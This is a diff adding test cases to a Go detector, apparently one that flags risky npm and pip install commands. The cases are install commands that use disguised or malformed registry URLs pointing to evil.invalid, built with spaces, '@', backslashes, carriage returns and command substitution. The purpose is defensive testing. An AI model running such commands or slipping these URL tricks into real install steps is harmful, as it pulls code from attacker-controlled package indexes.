@@ -295,6 +295,8 @@ func TestShellRiskNpmCustomRegistry(t *testing.T) {
 		{"npm install --registry http://registry.npmjs.org x", true},
 		{"npm install --registry https://registry.npmjs.org./ x", false},
 		{"npm install --registry https://registry.npmjs.org\r.evil.invalid x", true},
+		{`npm install --registry "https://registry.npmjs.org/ @evil.invalid/" x`, true},
+		{`npm install --registry 'https://registry.npmjs.org/\x' x`, true},
 		{"npm install --registry>/dev/null http://evil.invalid x", true},
 		{"npm install --registry</dev/null http://evil.invalid x", true},
 		{"npm install --registry=https://registry.npmjs.org/ x >/dev/null 2>&1", false},
@@ -508,6 +510,8 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 		{"pip install ${PIP_ARGS} foo", true},
 		{"pip install $(cat reqs.txt)", true},
 		{"pip install x#not-a-comment -i http://evil.invalid/simple", true},
+		{`pip install -i 'https://pypi.org/\evil.invalid/simple' foo`, true},
+		{"pip install -i 'https://pypi.org/ @evil.invalid/simple' foo", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
